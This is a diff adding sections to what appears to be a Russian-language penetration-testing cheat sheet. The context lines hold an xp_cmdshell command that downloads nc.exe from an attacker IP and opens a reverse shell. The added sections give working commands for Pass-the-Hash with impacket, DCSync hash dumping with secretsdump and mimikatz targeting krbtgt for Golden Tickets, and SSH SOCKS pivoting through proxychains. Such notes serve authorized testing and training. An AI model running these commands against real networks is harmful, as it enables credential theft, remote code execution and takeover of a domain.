@@ -43,6 +43,42 @@ xp_cmdshell certutil -urlcache -split -f http://<attacker-ip>:8000/nc.exe C:/Use
 xp_cmdshell C:/Users/Public/nc.exe -e cmd.exe <attacker-ip> <port>
 ```
 
+## Pass-the-Hash (NTLM-хэш вместо пароля)
+Если получен NTLM-хэш (дамп SAM/LSASS/NTDS, но не пароль) — им можно
+аутентифицироваться напрямую, без кракинга:
+```bash
+impacket-psexec '<domain>/<user>@<target>' -hashes :<ntlm_hash>
+impacket-wmiexec '<domain>/<user>@<target>' -hashes :<ntlm_hash>
+```
+Формат `-hashes` — `<LM_hash>:<NT_hash>`; если LM-часть неизвестна/не
+нужна — оставить пустой (`:<nt_hash>`), современные Windows LM не хранят.
+
+## DCSync (реплицировать хэши всего домена через MS-DRSR)
+Нужны права `Replicating Directory Changes` (обычно есть у Domain
+Admins/DC, либо выданы отдельной учётке через ACL):
+```bash
+# снять NTLM-хэши всех доменных юзеров удалённо, не трогая NTDS.dit на диске
+impacket-secretsdump '<domain>/<user>:<password>@<dc-ip>' -just-dc-ntlm
+
+# то же самое из mimikatz (на самом DC/с правами DA):
+# lsadump::dcsync /user:<domain>\krbtgt
+```
+`krbtgt` — отдельная цель интереса: его хэш позволяет собрать Golden
+Ticket (полный, не ограниченный по времени доступ как любой юзер домена).
+
+## Pivoting — доступ во внутреннюю сеть через скомпрометированный хост
+Если на взломанной машине есть второй сетевой интерфейс/доступ к сети,
+недоступной напрямую с атакующей машины — поднять SOCKS-прокси через SSH
+(если на хосте есть SSH-доступ под валидным юзером):
+```bash
+ssh -f -N -D 1080 <user>@<pivot-host>
+```
+`-D 1080` — динамический port-forward (SOCKS5-прокси на `localhost:1080`)
+`-f -N` — уйти в фон, не выполнять команду на хосте. Дальше через
+`proxychains` (`proxychains nmap ...`, `proxychains impacket-wmiexec ...`)
+можно обращаться к хостам внутренней сети так, будто вы сидите на
+pivot-хосте.
+
 ## Файл-шары как канал для payload'ов (put/get)
 ```bash
 smbclient -U <user> //<target>/<share>
